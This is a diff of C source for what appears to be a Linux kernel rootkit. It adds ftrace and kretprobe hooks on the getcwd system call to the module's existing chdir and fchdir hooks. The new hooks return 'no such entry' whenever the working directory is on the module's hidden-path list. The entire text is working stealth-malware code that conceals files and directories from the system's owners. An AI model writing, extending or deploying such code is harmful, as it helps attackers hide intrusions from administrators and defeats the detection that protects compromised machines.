@@ -3,11 +3,93 @@
 #include "../include/hiding_stat.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_directory_def.h"
+#include <linux/dcache.h>
+#include <linux/limits.h>
 
 static asmlinkage long (*orig_chdir)(const struct pt_regs *);
 static asmlinkage long (*orig_chdir32)(const struct pt_regs *);
 static asmlinkage long (*orig_fchdir)(const struct pt_regs *);
 static asmlinkage long (*orig_fchdir32)(const struct pt_regs *);
+static asmlinkage long (*orig_getcwd)(const struct pt_regs *);
+static asmlinkage long (*orig_getcwd32)(const struct pt_regs *);
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static notrace long nch_getcwd_common(const struct pt_regs *regs,
+                                      char __user *ubuf,
+                                      asmlinkage long (*orig)(const struct pt_regs *))
+{
+    long ret;
+    char *kbuf;
+    long n;
+
+    ret = orig(regs);
+    if (ret <= 0 || !ubuf)
+        return ret;
+    kbuf = __getname();
+    if (!kbuf)
+        return ret;
+    n = strncpy_from_user(kbuf, ubuf, PATH_MAX - 1);
+    if (n > 0) {
+        kbuf[n] = '\0';
+        if (should_hide_path_kern(kbuf)) {
+            __putname(kbuf);
+            return -ENOENT;
+        }
+    }
+    __putname(kbuf);
+    return ret;
+}
+
+static notrace asmlinkage long hook_getcwd(const struct pt_regs *regs)
+{
+    return nch_getcwd_common(regs, (char __user *)regs->di, orig_getcwd);
+}
+
+static notrace asmlinkage long hook_getcwd32(const struct pt_regs *regs)
+{
+    return nch_getcwd_common(regs, (char __user *)regs->bx, orig_getcwd32);
+}
+#else
+struct nch_getcwd_ctx {
+    char __user *buf;
+    unsigned long size;
+};
+#define NCH_GETCWD_BUF 512
+static DEFINE_PER_CPU(char[NCH_GETCWD_BUF], nch_getcwd_pcpu_buf);
+
+static int nch_getcwd_entry(struct kretprobe_instance *ri,
+                            struct pt_regs *regs)
+{
+    struct nch_getcwd_ctx *d = (struct nch_getcwd_ctx *)ri->data;
+    d->buf = (char __user *)regs->di;
+    d->size = (unsigned long)regs->si;
+    return 0;
+}
+
+static int nch_getcwd_ret(struct kretprobe_instance *ri,
+                          struct pt_regs *regs)
+{
+    struct nch_getcwd_ctx *d = (struct nch_getcwd_ctx *)ri->data;
+    long ret = (long)regs->ax;
+    char *buf;
+    long copied;
+
+    if (ret <= 0 || !d->buf || d->size == 0)
+        return 0;
+    buf = this_cpu_ptr(nch_getcwd_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, d->buf,
+                               min_t(long, min_t(long, ret, (long)d->size),
+                                     NCH_GETCWD_BUF - 1));
+    pagefault_enable();
+    if (copied <= 0)
+        return 0;
+    buf[copied] = '\0';
+    if (should_hide_path_kern(buf))
+        regs->ax = (unsigned long)(-ENOENT);
+    return 0;
+}
+#endif
 
 static notrace asmlinkage long hook_chdir(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->di;
@@ -78,6 +160,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_chdir", hook_chdir32, &orig_chdir32),
     HOOK("__x64_sys_fchdir", hook_fchdir, &orig_fchdir),
     HOOK("__ia32_sys_fchdir", hook_fchdir32, &orig_fchdir32),
+    HOOK("__x64_sys_getcwd", hook_getcwd, &orig_getcwd),
+    HOOK("__ia32_sys_getcwd", hook_getcwd32, &orig_getcwd32),
 };
 #else
 /* <4.17: kprobe backend. The plain sys_* wrappers carry the C ABI on
@@ -102,6 +186,8 @@ static int (*kp_fchdir)(struct pt_regs *);
 static struct ftrace_hook hooks[] = {
     HOOK("sys_chdir",  kpf_chdir,  &kp_chdir),
     HOOK("sys_fchdir", kpf_fchdir, &kp_fchdir),
+    KHOOK_KRET("sys_getcwd", nch_getcwd_entry, nch_getcwd_ret,
+               sizeof(struct nch_getcwd_ctx)),
 };
 #endif
 
